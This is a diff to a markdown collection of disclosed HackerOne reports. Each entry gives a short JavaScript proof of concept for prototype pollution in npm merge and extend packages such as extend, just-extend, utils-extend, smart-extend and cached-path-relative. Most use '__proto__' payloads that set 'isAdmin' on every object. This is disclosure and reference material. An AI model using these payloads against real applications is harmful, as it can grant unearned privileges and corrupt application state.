@@ -167,16 +167,6 @@ console.log({}.x);
     ]
 ```
 
-## #381185 Prototype pollution attack (extend) — nodejs-ecosystem — - — Uncontrolled Resource Consumption
-Source: `hackerone/reports/2018/381185.md` (https://hackerone.com/reports/381185)
-
-```
-let extend = require('extend');
-let payload = JSON.parse('{"__proto__": {"isAdmin": true}}');
-extend(true, {}, payload);
-console.log({}.isAdmin); // true
-```
-
 ## #878339 [extend-merge] Prototype pollution — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
 Source: `hackerone/reports/2020/878339.md` (https://hackerone.com/reports/878339)
 
@@ -205,19 +195,26 @@ json8mergepatch.apply(obj, JSON.parse('{ "__proto__": { "isAdmin": true }}'));
 console.log("After : " + obj.isAdmin);
 ```
 
-## #430291 Prototype pollution attack in just-extend — nodejs-ecosystem — - — Uncontrolled Resource Consumption
-Source: `hackerone/reports/2018/430291.md` (https://hackerone.com/reports/430291)
+## #381185 Prototype pollution attack (extend) — nodejs-ecosystem — - — Uncontrolled Resource Consumption
+Source: `hackerone/reports/2018/381185.md` (https://hackerone.com/reports/381185)
 
 ```
-var extend = require('just-extend');
-
-var payload1 = JSON.parse('{"constructor": {"prototype": {"isAdmin": true}}}');
-extend(true, {}, payload1);
+let extend = require('extend');
+let payload = JSON.parse('{"__proto__": {"isAdmin": true}}');
+extend(true, {}, payload);
 console.log({}.isAdmin); // true
+```
 
-var payload2 = JSON.parse('{"__proto__": {"isAdmin2": true}}');
-extend(true, {}, payload2);
-console.log({}.isAdmin2); // true
+## #801522 [utils-extend] Prototype pollution  — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
+Source: `hackerone/reports/2020/801522.md` (https://hackerone.com/reports/801522)
+
+```
+const { extend } = require('utils-extend');
+const payload = '{"__proto__":{"isAdmin":true}}'
+const emptyObject = {}
+const pollutionObject = JSON.parse(payload);
+extend({}, pollutionObject)
+console.log(emptyObject.isAdmin)  // true
 ```
 
 ## #390857 Prototype Pollution Vulnerability in noble Package — nodejs-ecosystem — - — None
@@ -237,16 +234,19 @@ console.log({}.x);
     noble.onServicesDiscover("__proto__", "x");
 ```
 
-## #801522 [utils-extend] Prototype pollution  — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
-Source: `hackerone/reports/2020/801522.md` (https://hackerone.com/reports/801522)
+## #430291 Prototype pollution attack in just-extend — nodejs-ecosystem — - — Uncontrolled Resource Consumption
+Source: `hackerone/reports/2018/430291.md` (https://hackerone.com/reports/430291)
 
 ```
-const { extend } = require('utils-extend');
-const payload = '{"__proto__":{"isAdmin":true}}'
-const emptyObject = {}
-const pollutionObject = JSON.parse(payload);
-extend({}, pollutionObject)
-console.log(emptyObject.isAdmin)  // true
+var extend = require('just-extend');
+
+var payload1 = JSON.parse('{"constructor": {"prototype": {"isAdmin": true}}}');
+extend(true, {}, payload1);
+console.log({}.isAdmin); // true
+
+var payload2 = JSON.parse('{"__proto__": {"isAdmin2": true}}');
+extend(true, {}, payload2);
+console.log({}.isAdmin2); // true
 ```
 
 ## #430831 Prototype pollution attack in node.extend — nodejs-ecosystem — - — Uncontrolled Resource Consumption
@@ -256,24 +256,6 @@ Source: `hackerone/reports/2018/430831.md` (https://hackerone.com/reports/430831
 let extend = require('node.extend');
 extend(true, {}, JSON.parse('{"__proto__": {"isAdmin": true}}'));
 console.log({}.isAdmin); // true
-```
-
-## #438274 Prototype pollution attack (smart-extend) — nodejs-ecosystem — - — None
-Source: `hackerone/reports/2019/438274.md` (https://hackerone.com/reports/438274)
-
-```
-var extend = require('smart-extend');
-
-var payload = '{"__proto__":{"polluted":"deep_done !"}}';
-var test = {};
-console.log("Before: ", test.polluted);
-extend.deep({},JSON.parse(payload));
-console.log("After: ", test.polluted);
-```
-
-```
-Before:  undefined
-After:  deep_done !
 ```
 
 ## #871156 [plain-object-merge] Prototype pollution — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
@@ -293,13 +275,22 @@ Before : undefined
 After : yes
 ```
 
-## #390847 Prototype Pollution Vulnerability in cached-path-relative Package — nodejs-ecosystem — - — Uncontrolled Resource Consumption
-Source: `hackerone/reports/2018/390847.md` (https://hackerone.com/reports/390847)
+## #438274 Prototype pollution attack (smart-extend) — nodejs-ecosystem — - — None
+Source: `hackerone/reports/2019/438274.md` (https://hackerone.com/reports/438274)
 
 ```
-var relative = require('cached-path-relative');
-relative('__proto__', 'x');
-console.log({}.x);
+var extend = require('smart-extend');
+
+var payload = '{"__proto__":{"polluted":"deep_done !"}}';
+var test = {};
+console.log("Before: ", test.polluted);
+extend.deep({},JSON.parse(payload));
+console.log("After: ", test.polluted);
+```
+
+```
+Before:  undefined
+After:  deep_done !
 ```
 
 ## #959987 [supermixer] Prototype pollution — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
@@ -402,6 +393,15 @@ index 100d4edf..b5127025 100644
  		// eslint-disable-next-line no-use-before-define
  		merge(tval, sval, options);
  	} else {
+```
+
+## #390847 Prototype Pollution Vulnerability in cached-path-relative Package — nodejs-ecosystem — - — Uncontrolled Resource Consumption
+Source: `hackerone/reports/2018/390847.md` (https://hackerone.com/reports/390847)
+
+```
+var relative = require('cached-path-relative');
+relative('__proto__', 'x');
+console.log({}.x);
 ```
 
 ## #878332 [object-path-set] Prototype pollution — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
